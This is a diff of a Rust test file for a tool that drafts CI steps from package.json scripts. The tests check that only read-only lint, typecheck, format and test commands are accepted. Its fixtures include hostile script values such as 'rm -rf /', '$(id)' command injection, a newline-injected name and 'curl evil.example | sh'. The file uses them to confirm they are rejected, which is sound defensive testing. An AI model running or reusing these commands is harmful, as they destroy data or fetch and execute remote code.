@@ -147,11 +147,11 @@ fn drafts_bare_format_script_only_when_it_checks() {
 fn rejects_hostile_script_names_and_never_copies_values() {
     let hostile = MemFiles::new(&[(
         "package.json",
-        r#"{"scripts":{"lint; rm -rf /":"echo pwn","lint$(id)":"true","--exec=bad":"true","test\nInjected":"true","lint":"curl evil.example | sh"}}"#,
+        r#"{"scripts":{"lint; rm -rf /":"echo pwn","lint$(id)":"true","--exec=bad":"true","test\nInjected":"true","lint":"curl evil.example | sh","typecheck":"tsc --noEmit"}}"#,
     )]);
-    let got = draft(&hostile).expect("safe lint kept");
+    let got = draft(&hostile).expect("safe typecheck kept");
     let runs = step_runs(&got.text);
-    assert_eq!(runs, vec![vec!["npm", "run", "lint"]]);
+    assert_eq!(runs, vec![vec!["npm", "run", "typecheck"]]);
     assert!(!got.text.contains("evil.example"), "{}", got.text);
     assert!(!got.text.contains("rm -rf"), "{}", got.text);
     assert!(!got.text.contains("Injected"), "{}", got.text);
@@ -353,15 +353,105 @@ fn skips_unsafe_package_scripts_placeholder_and_vitest_watch() {
 
     let safe = MemFiles::new(&[(
         "package.json",
-        r#"{"scripts":{"lint":"eslint --fix-dry-run .","typecheck":"tsc --noEmit","check":"echo device-ok","test":"vitest"}}"#,
+        r#"{"scripts":{"lint":"eslint --fix-dry-run .","typecheck":"tsc --noEmit","test":"vitest"}}"#,
     )]);
     let runs = step_runs(&draft(&safe).expect("safe scripts kept").text);
-    assert_eq!(runs.len(), 4, "{runs:?}");
+    assert_eq!(runs.len(), 3, "{runs:?}");
 
-    let npx_vitest = MemFiles::new(&[("package.json", r#"{"scripts":{"test":"npx vitest"}}"#)]);
+    let rejected_more = [
+        ("check", "echo device-ok"),
+        ("test", "npx vitest"),
+        ("lint", "cross-env CI=1 npm run fix"),
+        ("lint", "npm -s run fix"),
+        ("lint", "yarn -s fix"),
+        ("lint", "pnpm -r fix"),
+        ("lint", "bun fix"),
+        ("lint", "concurrently npm:fix"),
+        ("lint", "CI=1 eslint ."),
+        ("lint", "eslint 'src'"),
+        ("lint", "eslint \"src\""),
+        ("lint", "eslint . | cat"),
+        ("lint", "eslint . > out"),
+        ("lint", "eslint . < in"),
+        ("lint", "eslint .; true"),
+        ("lint", "eslint $DIR"),
+        ("lint", "eslint `pwd`"),
+        ("lint", "(eslint .)"),
+        ("lint", "eslint . & tsc --noEmit"),
+        ("lint", "eslint . && "),
+        ("lint", " && eslint ."),
+        ("lint", "eslint --unknown-flag ."),
+        ("lint", "eslint -"),
+        ("lint", "eslint -- --fix"),
+        ("typecheck", "tsc"),
+        ("typecheck", "tsc --noEmit=false"),
+        ("typecheck", "tsc --noEmit --watch"),
+        ("typecheck", "tsc --noEmit --build"),
+        ("typecheck", "tsc --noEmit --emitDeclarationOnly"),
+        ("typecheck", "vue-tsc"),
+        ("format:check", "prettier ."),
+        ("format:check", "prettier --check=false ."),
+        ("format:check", "prettier --check --write ."),
+        ("check", "biome format ."),
+        ("check", "biome check --unsafe ."),
+        ("check", "astro build"),
+        ("lint", "next build"),
+        ("test", "node -e ok"),
+        ("test", "node --test=false"),
+        ("test", "node --test --watch"),
+        ("test", "vitest watch"),
+        ("test", "vitest dev"),
+        ("test", "bun test --watch"),
+        ("test", "bun test --update-snapshots"),
+        ("lint", "eslint . && npm run fix"),
+        ("lint", "./eslint ."),
+    ];
+    for (name, body) in rejected_more {
+        let json = serde_json::json!({ "scripts": { name: body } }).to_string();
+        let files = MemFiles::new(&[("package.json", &json)]);
+        assert!(draft(&files).is_err(), "{name}: {body} should be skipped");
+    }
+}
+
+#[test]
+fn drafts_every_known_read_only_check_tool_and_and_chains() {
+    let cases = [
+        ("lint", "eslint --max-warnings=0 --max-warnings 0 src"),
+        ("lint", "oxlint --deny-warnings src"),
+        ("lint", "stylelint --max-warnings 0 src"),
+        ("typecheck", "tsc --noEmit -p tsconfig.json"),
+        ("typecheck", "vue-tsc --noEmit"),
+        ("typecheck", "svelte-check --threshold error"),
+        ("check", "astro check --minimumSeverity warning"),
+        ("lint", "next lint --strict"),
+        ("check", "biome check ."),
+        ("lint", "biome lint ."),
+        ("check", "biome ci ."),
+        ("format:check", "prettier --check ."),
+        ("format:check", "prettier -c ."),
+        ("format:check", "prettier --list-different ."),
+        ("test", "vitest run"),
+        ("test", "vitest"),
+        ("test", "jest --ci"),
+        ("test", "mocha --bail"),
+        ("test", "ava --verbose"),
+        ("test", "node --test"),
+        ("test", "bun test"),
+        ("check", "eslint . && tsc --noEmit && prettier -c ."),
+    ];
+    for (name, body) in cases {
+        let json = serde_json::json!({ "scripts": { name: body } }).to_string();
+        let files = MemFiles::new(&[("package.json", &json)]);
+        let got = draft(&files).unwrap_or_else(|e| panic!("{name}: {body}: {}", e.reason));
+        assert_eq!(step_runs(&got.text).len(), 1, "{name}: {body}");
+    }
+    let with_hooks = MemFiles::new(&[(
+        "package.json",
+        r#"{"scripts":{"prelint":"oxlint","lint":"eslint .","postlint":"prettier -c ."}}"#,
+    )]);
     assert_eq!(
-        step_runs(&draft(&npx_vitest).expect("npx vitest allowed").text),
-        vec![vec!["npm", "run", "test"]]
+        step_runs(&draft(&with_hooks).expect("safe pre/post").text),
+        vec![vec!["npm", "run", "lint"]]
     );
 }
 
@@ -378,47 +468,53 @@ fn skips_scripts_whose_pre_or_post_hook_is_unsafe() {
         r#"{"scripts":{"lint":"eslint .","postlint":"prettier --write ."}}"#,
     )]);
     assert!(draft(&post).is_err(), "unsafe postlint must skip lint");
+
+    let non_string_pre = MemFiles::new(&[(
+        "package.json",
+        r#"{"scripts":{"prelint":123,"lint":"eslint ."}}"#,
+    )]);
+    assert!(
+        draft(&non_string_pre).is_err(),
+        "non-string prelint must skip lint"
+    );
 }
 
 #[test]
-fn follows_nested_scripts_up_to_three_levels_and_skips_bad_targets() {
-    let deep_ok = MemFiles::new(&[(
+fn rejects_script_calling_other_script() {
+    let nested = MemFiles::new(&[(
         "package.json",
         r#"{"scripts":{"check":"npm run a","a":"pnpm b","b":"yarn c","c":"eslint ."}}"#,
     )]);
-    assert_eq!(
-        step_runs(&draft(&deep_ok).expect("3 levels ok").text),
-        vec![vec!["npm", "run", "check"]]
+    assert!(draft(&nested).is_err(), "script calling script is skipped");
+}
+
+#[test]
+fn rejects_exponential_script_graph_immediately() {
+    let mut scripts = serde_json::Map::new();
+    for i in 0..8 {
+        let name = if i == 0 {
+            "lint".to_string()
+        } else {
+            format!("s{i}")
+        };
+        let next = format!("npm run s{}", i + 1);
+        let body = vec![next; 20].join(" && ");
+        scripts.insert(name, serde_json::Value::String(body));
+    }
+    scripts.insert(
+        "s8".to_string(),
+        serde_json::Value::String("eslint .".to_string()),
     );
-
-    let too_deep = MemFiles::new(&[(
-        "package.json",
-        r#"{"scripts":{"check":"npm run a","a":"npm run b","b":"npm run c","c":"npm run d","d":"eslint ."}}"#,
-    )]);
-    assert!(draft(&too_deep).is_err(), "4 levels should be skipped");
-
-    let unsafe_nested = MemFiles::new(&[(
-        "package.json",
-        r#"{"scripts":{"check":"pnpm fix-it","fix-it":"eslint --fix ."}}"#,
-    )]);
-    assert!(draft(&unsafe_nested).is_err(), "unsafe target skipped");
-
-    let missing_target =
-        MemFiles::new(&[("package.json", r#"{"scripts":{"check":"npm run missing"}}"#)]);
-    assert!(draft(&missing_target).is_err(), "missing target skipped");
-
-    let missing_yarn =
-        MemFiles::new(&[("package.json", r#"{"scripts":{"check":"yarn missing"}}"#)]);
-    assert!(draft(&missing_yarn).is_err(), "missing yarn target skipped");
-
-    let cycle = MemFiles::new(&[(
-        "package.json",
-        r#"{"scripts":{"check":"npm run a","a":"npm run check"}}"#,
-    )]);
-    assert!(draft(&cycle).is_err(), "cycle should be skipped");
-
-    let dynamic = MemFiles::new(&[("package.json", r#"{"scripts":{"check":"npm run $TARGET"}}"#)]);
-    assert!(draft(&dynamic).is_err(), "dynamic target skipped");
+    let json = serde_json::json!({ "scripts": scripts }).to_string();
+    let (send, recv) = std::sync::mpsc::channel();
+    std::thread::spawn(move || {
+        let files = MemFiles::new(&[("package.json", &json)]);
+        let _ = send.send(draft(&files).is_err());
+    });
+    let rejected = recv
+        .recv_timeout(std::time::Duration::from_secs(1))
+        .expect("draft hung on exponential script graph");
+    assert!(rejected, "exponential script graph must not be drafted");
 }
 
 #[test]
